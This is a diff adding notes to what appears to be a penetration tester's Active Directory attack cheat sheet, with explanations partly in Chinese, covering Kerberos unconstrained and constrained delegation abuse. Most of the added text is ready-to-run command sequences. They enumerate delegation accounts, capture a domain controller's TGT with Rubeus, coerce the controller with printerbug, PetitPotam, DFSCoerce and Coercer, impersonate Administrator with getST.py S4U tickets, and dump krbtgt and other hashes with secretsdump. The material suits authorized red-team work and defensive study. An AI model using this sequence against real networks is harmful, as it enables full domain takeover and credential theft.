@@ -3,6 +3,68 @@ https://bloodhound.specterops.io/resources/edges/overview
 It's worth familiarizing yourself with all of the BloodHound edges and as many Active Directory Extended Rights as possible as you never know when you may encounter a less common one during an assessment.  
 # Delegation Attacks
 >The essence of delegation abuse: The delegation mechanism allows “an account to access another service on behalf of any user.” If you control this “trusted for delegation” account, you can use it to impersonate a domain administrator and access the target. This is equivalent to holding a power of attorney that allows you to sign on behalf of anyone at will.
+### Unconstrained Delegation Attack
+>原理一句话：配置了非约束委派的机器（比如 WEB01），任何用户只要向它认证过，它的内存里就缓存了该用户的 TGT。如果你控制了这台机器，并且能诱骗一台高权机器（比如域控）向它认证，你就能抓到域控的 TGT。
+```
+# ===== 第一步：找非约束委派机器 =====
+Get-DomainComputer -Unconstrained | select dnshostname, useraccountcontrol
+# 或 PowerView：
+Get-NetComputer -Unconstrained
+
+# ===== 第二步：在已控的非约束机器上启动票据监控（需要 SYSTEM）=====
+.\Rubeus.exe monitor /interval:5 /filteruser:DC01$ /nowrap
+# /interval:5     每 5 秒轮询一次 LSASS
+# /filteruser     只看域控机器账户的票
+# /nowrap         单行输出，方便复制
+
+# ===== 第三步：强制域控向你的机器认证（Printerbug）=====
+# 在攻击机（Linux）上：
+python3 printerbug.py corp.local/lowpriv:Password123@10.10.10.1 WEB01.corp.local
+# 含义：让 10.10.10.1（域控）去认证 WEB01.corp.local（你控制的非约束机器）
+
+# ===== 域控关了 Print Spooler？用备选方案 =====
+# PetitPotam（MS-EFSRPC）
+python3 PetitPotam.py -u lowpriv -p Password123 -d corp.local WEB01.corp.local 10.10.10.1
+
+# DFSCoerce（MS-DFSNM，域控上 DFS 服务常驻）
+python3 dfscoerce.py -u lowpriv -p Password123 -d corp.local WEB01.corp.local 10.10.10.1
+
+# 统一工具 Coercer（自动枚举所有可用强制认证手段）
+coercer coerce -u lowpriv -p Password123 -d corp.local -t 10.10.10.1 -l WEB01.corp.local
+
+# ===== 第四步：捕获域控 TGT 后，注入并用它 DCSync =====
+.\Rubeus.exe ptt /ticket:doIFuj...base64...
+
+# 用域控机器账户的票去做 DCSync
+# （Linux 侧把 base64 转成 ccache 后）
+python3 secretsdump.py -k -no-pass corp.local/'DC01$'@dc01.corp.local -just-dc-user krbtgt
+```
+### Constrained Delegation Attacks
+>原理一句话：某账户（比如 SVC_WEB）被配置了 msDS-AllowedToDelegateTo，允许它代表用户访问指定服务。如果你拿到了这个账户的密码或哈希，就能用 S4U2Self + S4U2Proxy 协议，冒充任意用户（含域管）去访问那个服务。
+```
+# ===== 第一步：找约束委派账户 =====
+Get-DomainUser -TrustedToAuth | select samaccountname, msds-allowedtodelegateto
+Get-DomainComputer -TrustedToAuth
+# 或直接 LDAP 查：msDS-AllowedToDelegateTo 非空的
+
+# ===== 第二步：用 getST.py 请求冒充票据（Impacket）=====
+# 已知 SVC_WEB 的密码：
+python3 getST.py -spn cifs/dc01.corp.local -impersonate Administrator \
+  -dc-ip 10.10.10.1 corp.local/svc_web:Password123
+
+# 已知 SVC_WEB 的哈希：
+python3 getST.py -spn cifs/dc01.corp.local -impersonate Administrator \
+  -dc-ip 10.10.10.1 -hashes :<NTLM哈希> corp.local/svc_web
+
+# 输出的 ccache 会像这样：Administrator@cifs_dc01.corp.local@CORP.LOCAL.ccache
+
+export KRB5CCNAME=Administrator@cifs_dc01.corp.local@CORP.LOCAL.ccache
+python3 secretsdump.py -k -no-pass corp.local/Administrator@dc01.corp.local
+
+# ===== Rubeus 方式（Windows 侧，一条命令完成）=====
+.\Rubeus.exe s4u /user:svc_web /rc4:<哈希> /impersonateuser:Administrator \
+  /msdsspn:cifs/dc01.corp.local /ptt
+```
 
 # ACL Abuse
 ### Enumeration ACL
